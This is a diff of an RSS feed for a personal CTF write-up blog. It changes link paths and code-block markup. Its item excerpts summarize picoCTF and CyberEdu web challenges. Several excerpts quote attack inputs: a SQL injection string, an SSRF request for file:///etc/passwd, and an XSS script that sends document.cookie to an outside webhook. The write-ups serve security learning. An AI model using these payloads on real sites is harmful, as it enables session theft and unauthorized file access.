+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/forbiddenpaths-writeup/solve.png#center&#34;&gt;&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico Irish Name Repo 1, 2, 3 Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/irishnamerepo-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/irishnamerepo-writeup/</link>
       <pubDate>Wed, 01 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/irishnamerepo-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/irishnamerepo-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Do you think you can log us in? Try to see if you can login!&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;Another super easy challenge.&lt;/p&gt;
 &lt;h2 id=&#34;irish-name-repo-1&#34;&gt;Irish Name Repo 1&lt;/h2&gt;
 &lt;p&gt;Opening the request, we can see a &amp;ldquo;debug&amp;rdquo; parameter or whatever it&amp;rsquo;s called, and it enables us to see our queries. I don&amp;rsquo;t even think it was necessary since this was just the simplest form of SQLi.&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/irishnamerepo-writeup/flagh.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/irishnamerepo-writeup/flagh.png#center&#34;&gt;&lt;/p&gt;
 &lt;h2 id=&#34;irish-name-repo-2&#34;&gt;Irish Name Repo 2&lt;/h2&gt;
 &lt;p&gt;Same stuff&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/irishnamerepo-writeup/flag2.png#center&#34;&gt;&lt;/p&gt;</description>
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/irishnamerepo-writeup/flag2.png#center&#34;&gt;&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico Web Gauntlet 2 &amp; 3 Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/webgauntlet2-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/webgauntlet2-writeup/</link>
       <pubDate>Wed, 01 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/webgauntlet2-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/webgauntlet2-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;This website looks familiar&amp;hellip; Log in as admin.&lt;/p&gt;
 &lt;hr&gt;
@@ -400,9 +521,9 @@
     </item>
     <item>
       <title>Pico JaWT Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/jawt-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/jawt-writeup/</link>
       <pubDate>Tue, 31 Mar 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/jawt-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/jawt-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Check the admin scratchpad!&lt;/p&gt;
 &lt;hr&gt;
@@ -412,23 +533,23 @@
     </item>
     <item>
       <title>Pico Web Gauntlet Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/webgauntlet-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/webgauntlet-writeup/</link>
       <pubDate>Tue, 31 Mar 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/webgauntlet-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/webgauntlet-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Can you beat the filters? Log in as admin.&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;We need to log in as admin, through SQLi, and we have 5 rounds to beat.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;First, by submitting a single &amp;rsquo; as the password, we get the SQL engine right away, SQLite3.&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/webgauntlet-writeup/sqlite3.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/webgauntlet-writeup/sqlite3.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;However, sending the &lt;code&gt;user=admin&lt;/code&gt; and &lt;code&gt;pass=&#39; or 1=1--&lt;/code&gt; didn&amp;rsquo;t work send us to the next phase, but returned a 302 page. So I turned to PayloadAllTheThings, and to practice my python skills, wrote this:&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico It is my Birthday Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/itsmybirthday-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/itsmybirthday-writeup/</link>
       <pubDate>Mon, 30 Mar 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/itsmybirthday-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/itsmybirthday-writeup/</guid>
       <description>&lt;p&gt;Yes. That&amp;rsquo;s right. I&amp;rsquo;m going back to finish the pico web category, because I feel like the ones I have left on CyberEdu are a little too difficult for the OSCJ which is next month. And pico is, well, pico-leveled.&lt;/p&gt;
 &lt;p&gt;And I will only have writeups for the pico challenges that take more than two minutes to solve.&lt;/p&gt;
 &lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
@@ -436,18 +557,18 @@
     </item>
     <item>
       <title>CyberEdu casual-defence Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/casualdefence-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/casualdefence-writeup/</link>
       <pubDate>Sun, 29 Mar 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/casualdefence-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/casualdefence-writeup/</guid>
       <description>&lt;p&gt;I haven&amp;rsquo;t done a web challenge outside a ctf in quite a while, so let&amp;rsquo;s see how this goes!&lt;/p&gt;
 &lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;In light of recent events related to the cyber attack, we have prepared a mirror environment of the defaced website so you can have a look. Moreover, both the mirror and production environments retain a copy of the defacement file and up-to-date security policies that prevent any access to our systems.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu badimg Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/badimg-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/badimg-writeup/</link>
       <pubDate>Wed, 18 Feb 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/badimg-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/badimg-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Web apps are everywhere, so are the bugs.&lt;/p&gt;
 &lt;hr&gt;
@@ -459,9 +580,9 @@
     </item>
     <item>
       <title>CyberEdu formula1 Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/formula1-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/formula1-writeup/</link>
       <pubDate>Mon, 02 Feb 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/formula1-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/formula1-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Only a champion can win this race. Enter the secret pit stop and claim your flag!&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
@@ -469,55 +590,68 @@
     </item>
     <item>
       <title>CyberEdu ultra-crawl Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/ultracrawl-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/ultracrawl-writeup/</link>
       <pubDate>Mon, 26 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/ultracrawl-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/ultracrawl-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Here is your favorite proxy for crawling minimal websites.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;This looks like some sort of crawler that mirrors the given page&amp;rsquo;s response. After a pipedream webhook, looks like they&amp;rsquo;re using &lt;code&gt;Python-urllib/3.6&lt;/code&gt;.&lt;/p&gt;
 &lt;p&gt;Some classic SSRF, we can just feed this crawler a &lt;code&gt;file:///etc/passwd&lt;/code&gt; and surprise, it works!&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/ultracrawl-writeup/etc.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/ultracrawl-writeup/etc.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;Now we just need to figure our where our flag is - if we input a wrong file location, we get a 500. From /etc/passwd, looks like we have a /home/ctf user, so let&amp;rsquo;s look for the flag there.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu the-code Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/thecode-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/thecode-writeup/</link>
       <pubDate>Sun, 25 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/thecode-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/thecode-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Look, the code is there. Enjoy.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;More php fun.&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/thecode-writeup/src.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/thecode-writeup/src.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;We have two arguments here, &lt;code&gt;start&lt;/code&gt; (actually start the challenge) and &lt;code&gt;arg&lt;/code&gt;. Then, after blacklisting the following in &lt;code&gt;arg&lt;/code&gt;: &lt;code&gt;php &amp;gt; &amp;amp; $ :&lt;/code&gt;, they execute &lt;code&gt;shell_exec(&amp;quot;find /tmp -iname &amp;quot;.escapeshellcmd($_GET[&#39;arg&#39;]))&lt;/code&gt;.&lt;/p&gt;
 &lt;p&gt;That means they return the &lt;code&gt;toupper&lt;/code&gt; version of what that command returns, which is b64 encoded, and more exactly the result of the files that are named like &lt;code&gt;arg&lt;/code&gt; in /tmp.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu puzzled Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/puzzled-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/puzzled-writeup/</link>
       <pubDate>Sun, 18 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/puzzled-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/puzzled-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;How puzzled can you get with php?&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;I really didn&amp;rsquo;t feel like doing php challenges but I did it anyways.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;We get a &lt;code&gt;php&lt;/code&gt; source file with what looks like login. If we don&amp;rsquo;t provide a pass, the source gets leaked.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-php&#34; data-lang=&#34;php&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;isset&lt;/span&gt;($_GET[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;pass&amp;#39;&lt;/span&gt;])){
+&lt;div class=&#34;highlight&#34;&gt;&lt;div style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;
+&lt;table style=&#34;border-spacing:0;padding:0;margin:0;border:0;&#34;&gt;&lt;tr&gt;&lt;td style=&#34;vertical-align:top;padding:0;margin:0;border:0;&#34;&gt;
+&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;1
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;2
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;3
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;4
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;5
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;6
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;7
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td style=&#34;vertical-align:top;padding:0;margin:0;border:0;;width:100%&#34;&gt;
+&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-php&#34; data-lang=&#34;php&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;isset&lt;/span&gt;($_GET[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;pass&amp;#39;&lt;/span&gt;])){
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    $pass &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;generateRandomString&lt;/span&gt;(&lt;span style=&#34;color:#ae81ff&#34;&gt;95&lt;/span&gt;);
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    $user_input &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;json_decode&lt;/span&gt;($_GET[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;pass&amp;#39;&lt;/span&gt;]);
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; ($pass &lt;span style=&#34;color:#f92672&#34;&gt;!=&lt;/span&gt; $user_input&lt;span style=&#34;color:#f92672&#34;&gt;-&amp;gt;&lt;/span&gt;&lt;span style=&#34;color:#a6e22e&#34;&gt;pass&lt;/span&gt;) {
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        &lt;span style=&#34;color:#a6e22e&#34;&gt;header&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;HTTP/1.0 403 Forbidden&amp;#39;&lt;/span&gt;);
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        &lt;span style=&#34;color:#66d9ef&#34;&gt;exit&lt;/span&gt;;
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    }
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;They generate a random 95 letter long password, decode the json of our &lt;code&gt;pass&lt;/code&gt;, and hit us with a 403 if the password isn&amp;rsquo;t correct. But the comparison is done with &lt;code&gt;!=&lt;/code&gt;, not &lt;code&gt;!==&lt;/code&gt;. For example, &lt;code&gt;5!=&amp;quot;5&amp;quot;&lt;/code&gt; would return false, while &lt;code&gt;5!==&amp;quot;5&amp;quot;&lt;/code&gt; would return true.&lt;/p&gt;</description>
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;They generate a random 95 letter long password, decode the json of our &lt;code&gt;pass&lt;/code&gt;, and hit us with a 403 if the password isn&amp;rsquo;t correct. But the comparison is done with &lt;code&gt;!=&lt;/code&gt;, not &lt;code&gt;!==&lt;/code&gt;. For example, &lt;code&gt;5!=&amp;quot;5&amp;quot;&lt;/code&gt; would return false, while &lt;code&gt;5!==&amp;quot;5&amp;quot;&lt;/code&gt; would return true.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu js-magic Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/jsmagic-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/jsmagic-writeup/</link>
       <pubDate>Thu, 15 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/jsmagic-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/jsmagic-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Javascript Obfuscation 101.&lt;/p&gt;
 &lt;hr&gt;
@@ -527,34 +661,34 @@
     </item>
     <item>
       <title>CyberEdu rundown Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/rundown-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/rundown-writeup/</link>
       <pubDate>Thu, 15 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/rundown-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/rundown-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;A rundown, informally known as a pickle or the hotbox, is a situation in the game of baseball that occurs when the baserunner is stranded between two bases, also known as no-man&amp;rsquo;s land, and is in jeopardy of being tagged out.&amp;quot; &amp;hellip; if you stopped in the first part of the definition you are one of ours.&lt;/p&gt;
 &lt;hr&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/rundown-writeup/pin.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/rundown-writeup/pin.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;This is &lt;em&gt;EXACTLY&lt;/em&gt; like &lt;a href=&#34;irinasusca.github.io/writeup-blog/slightly-broken&#34;&gt;slightly-broken&lt;/a&gt; (you could take a look at it, it&amp;rsquo;s short), except the &lt;code&gt;pin&lt;/code&gt; things are actually being used!&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu slightly-broken Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/slightlybroken-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/slightlybroken-writeup/</link>
       <pubDate>Tue, 13 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/slightlybroken-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/slightlybroken-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;For this one, only contact admins for socialising with them. Do not contact them for errors at this challenge.&lt;/p&gt;
 &lt;hr&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;We bump into some errors, but look at this section of a response:&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/slightlybroken-writeup/hint.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/slightlybroken-writeup/hint.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;This is part of the Flask/Werkzeug&amp;rsquo;s interactive debugger, and we see it because of the error.&lt;/p&gt;
 &lt;p&gt;To execute a command, we need the params &lt;code&gt;__debugger__: &#39;yes&#39;, cmd: &#39;pinauth&#39;, pin: pin, s: SECRET&lt;/code&gt; as json. In a &lt;code&gt;GET&lt;/code&gt; request, because Workzeug uses &lt;code&gt;GET&lt;/code&gt;s not &lt;code&gt;POST&lt;/code&gt;.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu downloader-v1 Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/downloaderv1-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/downloaderv1-writeup/</link>
       <pubDate>Mon, 12 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/downloaderv1-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/downloaderv1-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Don&amp;rsquo;t you find it frustrating when you have uploaded some files on a website but you&amp;rsquo;re are not sure if the download button works? Me neither. But some people did. Is there even demand for such a service?&lt;/p&gt;
 &lt;hr&gt;
@@ -563,9 +697,9 @@
     </item>
     <item>
       <title>CyberEdu manual-review Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/manualreview-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/manualreview-writeup/</link>
       <pubDate>Mon, 12 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/manualreview-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/manualreview-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;For any coffe machine issue please open a ticket at the IT support department.&lt;/p&gt;
 &lt;p&gt;Flag format: ctf{sha256}&lt;/p&gt;
@@ -573,49 +707,80 @@
 &lt;hr&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;This look familiar?&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/manualreview-writeup/xss.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/manualreview-writeup/xss.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;Alright, so XSS is confirmed, and we have two types of cookies.&lt;/p&gt;
 &lt;p&gt;First, the CSRF protection tokens, &lt;code&gt;XSTF-TOKEN&lt;/code&gt;, then the &lt;code&gt;manual_review_session&lt;/code&gt;, which actually stores the current session/user.&lt;/p&gt;
 &lt;p&gt;I sent a  &lt;code&gt;&amp;lt;script&amp;gt; fetch(&#39;https://myprivatelinkwithlimitedrequests.m.pipedream.net/?cookie=&#39; + encodeURIComponent(document.cookie)); &amp;lt;/script&amp;gt;&lt;/code&gt; and look at what we got -&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu broken-login Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/brokenlogin-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/brokenlogin-writeup/</link>
       <pubDate>Sat, 10 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/brokenlogin-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/brokenlogin-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Intern season is up again and our new intern Alex had to do a simple login page. Not only the login page is not working properly, it is also highly insecure&amp;hellip;&lt;/p&gt;
 &lt;hr&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;This is how our POST requests are sent.&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/brokenlogin-writeup/pic1.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/brokenlogin-writeup/pic1.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;Then, another GET is made: &lt;code&gt;GET /auth?username=67616761&amp;amp;password=9748ae63d43e39bb35e3060fbde9f34c731d4173f8b579441404bed6f485644335fca004f512c6602f77549e0aa5e23fec9a8b3979d61a73b9eb414ee9a27ca6&lt;/code&gt;.&lt;/p&gt;
 &lt;p&gt;That&amp;rsquo;s a sha512 hash. I&amp;rsquo;m thinking, why don&amp;rsquo;t we try rockyou.txt? We can just sha512 each entry, send it, and see if we get a response with a content length higher than 0. That failed though.&lt;/p&gt;</description>
     </item>
     <item>
       <title>CyberEdu file-crawler Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/filecrawler-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/filecrawler-writeup/</link>
       <pubDate>Sat, 10 Jan 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/filecrawler-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/filecrawler-writeup/</guid>
       <description>&lt;p&gt;I was stuck between starting to study heap properly or keep doing web challenges, and I guess here we are.&lt;/p&gt;
 &lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Find the vulnerability and get the flag. The flag is located in a temporary folder.&lt;/p&gt;
 &lt;hr&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;I inspected the original GET request with burp:&lt;/p&gt;
